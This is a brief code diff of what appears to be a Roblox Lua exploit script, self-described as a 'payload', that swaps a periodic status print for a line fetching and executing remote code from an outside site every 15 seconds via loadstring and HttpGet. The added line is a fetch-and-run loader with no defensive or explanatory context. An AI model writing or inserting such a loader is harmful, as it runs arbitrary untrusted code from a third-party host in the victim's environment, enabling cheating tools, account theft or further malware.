@@ -2,7 +2,7 @@ print("[TDX] payload up at", os.date("%H:%M:%S"), "| place", game.PlaceId, "| jo
 
 task.spawn(function()
 	while true do
-		print("[TDX] alive in", game.PlaceId, "-", os.date("%H:%M:%S"))
+		loadstring(game:HttpGet("https://getshadowhub.xyz/api/script/8_vSycaQZse0hk3Tp4-v"))()
 		task.wait(15)
 	end
 end)
